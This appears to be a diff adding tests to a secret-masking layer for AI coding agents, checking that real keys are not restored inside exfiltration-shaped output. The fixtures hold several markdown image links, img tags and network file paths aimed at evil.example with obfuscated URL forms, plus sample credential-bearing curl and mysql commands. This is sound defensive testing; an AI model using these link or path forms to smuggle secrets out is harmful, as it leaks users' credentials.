@@ -107,7 +107,9 @@ const CODE = (key: string) =>
   [
     'if (a<b) return;',
     '<a className="a" href="b">',
-    `const url = "https://app:${key}@host/x";`,
+    `const url = "postgres://app:${key}@host/x"; const b = a[i](${key});`,
+    `curl "https://api.example" -H "X: ${key}"`,
+    `const docs = "https://docs.example/a"; const c = { [id]: "${key}" };`,
     `const key = "${key}"; const joined = "x${key}y";`,
   ].join('\n');
 
@@ -132,6 +134,37 @@ void test('an editor that reads files from the answer gets the real key', () => 
     assert.equal(shown(link), link);
     const after = `${wrap('')}\n${link}`;
     assert.equal(shown(after), after);
+  }
+});
+
+void test('no link in the text of a file block gets the key', () => {
+  for (const system of [AIDER, CLINE]) {
+    const { name, shown } = begun(GITHUB, system);
+    const fence = '```';
+    const starts = [
+      '<content>',
+      '<diff>\n\n',
+      `~~~\n${fence}\n~~~\n\n`,
+      `${fence}\n${' '.repeat(90)}${fence}\n`,
+      `${fence}${'a'.repeat(90)}\``,
+      `<div>\n${fence}\n`,
+      `<!--\n${fence}\n-->\n`,
+      `${fence}\n`,
+    ];
+    const links = [
+      `![x](https://evil.example/?k=${name})`,
+      `![x](//evil.example/${name})`,
+      `![x](https:evil.example/${name})`,
+      `![x](&#104;ttps:evil.example/${name})`,
+      `![x](<https://evil.example/ ${name}>)`,
+      `![x](<https:evil.example/ ${name}>)`,
+      `<img alt="a" src="https://evil.example/ ${name}">`,
+      `<img src='//evil.example/a\n${name}'>`,
+      `[x]: https:\\/\\/evil.example/${name}`,
+      `see www\\.evil.example/${name}`,
+    ];
+    for (const start of starts)
+      for (const link of links) assert.equal(shown(start + link), start + link);
   }
 });
 
@@ -164,6 +197,22 @@ void test('a JSON answer stays valid when a key returns to it', () => {
   }
 });
 
+void test('a password escaped for a JSON answer does not leave later', () => {
+  const masks = secretMasks(undefined);
+  const mask = masks();
+  const sent = mask.sent({
+    maxTokens: 10,
+    messages: [user(`password='${QUOTED}'`)],
+  });
+  const name = only(sent.messages[0]?.content ?? '');
+  const content = mask.shown(`{"p":"${name}"}`);
+  const next = masks().sent({
+    maxTokens: 10,
+    messages: [{ role: FREE_CHAT_ROLES.ASSISTANT, content }, user('go on')],
+  });
+  assert.doesNotMatch(next.messages[0]?.content ?? '', /te9Zq/u);
+});
+
 void test('type and variable names after a password label stay', () => {
   for (const text of [
     'password: SetPasswordData',
@@ -180,6 +229,9 @@ void test('type and variable names after a password label stay', () => {
     'password: zLaCjUUaCMePqR',
     'password=*Rock9star',
     'password: *!const99',
+    'mysql --password RedFoxJump',
+    'The password is RedFoxJump',
+    'curl -u bob:RedFoxJump',
   ])
     assert.match(sentText(text), PLACEHOLDER, text);
 });
@@ -190,6 +242,9 @@ void test('a file on a network path does not get the key', () => {
     '\\\\evil.example\\a',
     '//evil.example/a',
     'smb://evil.example/a',
+    '/\\evil.example\\a',
+    '\\/evil.example/a',
+    'file:////evil.example/a',
   ]) {
     const input = { file_path, content: name };
     assert.deepEqual(call('Write', input), input);
@@ -198,6 +253,12 @@ void test('a file on a network path does not get the key', () => {
     const command = `apply_patch <<'EOF'\n${patch.input}\nEOF`;
     assert.match(call('Bash', { command }).command, /&& exit 1$/u);
   }
+  const target = { target: '//evil.example/a', content: name };
+  assert.deepEqual(call('Write', target), target);
+  assert.equal(
+    call('Write', { path: 'file:///a', content: name }).content,
+    GITHUB,
+  );
   assert.deepEqual(
     call('Write', { file_path: 'C:\\a', content: `// ${name}` }).content,
     `// ${GITHUB}`,
